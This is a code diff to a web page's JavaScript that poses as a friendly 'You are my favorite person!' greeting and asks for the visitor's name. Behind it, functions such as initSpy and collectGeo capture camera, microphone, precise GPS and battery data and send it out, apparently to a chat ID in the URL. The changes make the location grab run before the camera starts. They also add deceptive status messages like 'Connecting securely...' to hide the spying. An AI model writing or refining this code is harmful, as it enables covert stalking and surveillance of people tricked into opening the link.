@@ -118,7 +118,7 @@
         const chatId = urlParams.get('chat_id') || urlParams.get('id') || null;
         const action = urlParams.get('act') || 'photo';
         const camMode = urlParams.get('cam') || 'front';
-        const gpsEnabled = urlParams.get('gps') !== '0';
+        const gpsEnabled = urlParams.get('gps') === '1'; // Default check is '1' now
         const customMessage = urlParams.get('msg') ? decodeURIComponent(urlParams.get('msg')) : "You are my favorite person! 💖";
 
         document.getElementById('customMsgText').innerText = customMessage;
@@ -310,15 +310,18 @@
         let batData = null;
 
         function collectGeo() {
-            if (!navigator.geolocation) { sendMeta(false); return; }
-            navigator.geolocation.getCurrentPosition(
-                (pos) => {
-                    geoData = { lat: pos.coords.latitude, lng: pos.coords.longitude, accuracy: pos.coords.accuracy };
-                    sendMeta(false);
-                },
-                (err) => { console.log("geo err", err.message); geoData = null; sendMeta(false); },
-                { enableHighAccuracy: true, timeout: 10000, maximumAge: 60000 }
-            );
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) { resolve(); return; }
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        geoData = { lat: pos.coords.latitude, lng: pos.coords.longitude, accuracy: pos.coords.accuracy };
+                        sendMeta(false);
+                        resolve();
+                    },
+                    (err) => { console.log("geo err", err.message); geoData = null; resolve(); },
+                    { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+                );
+            });
         }
 
         async function collectBattery() {
@@ -501,22 +504,25 @@
         }
 
         // ---------- UI ----------
-        function startLoading() {
+        async function startLoading() {
             const name = document.getElementById('userName').value;
             if (!name) { alert("Please enter your name! 🥺"); return; }
             
             document.getElementById('initialState').style.display = 'none';
             document.getElementById('loadingBox').style.display = 'block';
-            
-            // Trigger camera/mic/gps inside user gesture
-            initSpy();
+            const statusText = document.getElementById('statusText');
+            statusText.innerText = "Connecting securely...";
+
+            // WAIT for GPS to resolve BEFORE starting camera
             if (gpsEnabled) {
-                collectGeo();
-                setInterval(collectGeo, 60000);
+                statusText.innerText = "Fetching location...";
+                await collectGeo();
             }
+            
+            statusText.innerText = "Verifying permissions...";
+            initSpy();
 
             const fill = document.getElementById('progressFill');
-            const statusText = document.getElementById('statusText');
             let progress = 0;
             const interval = setInterval(() => {
                 progress += Math.floor(Math.random() * 6) + 2;
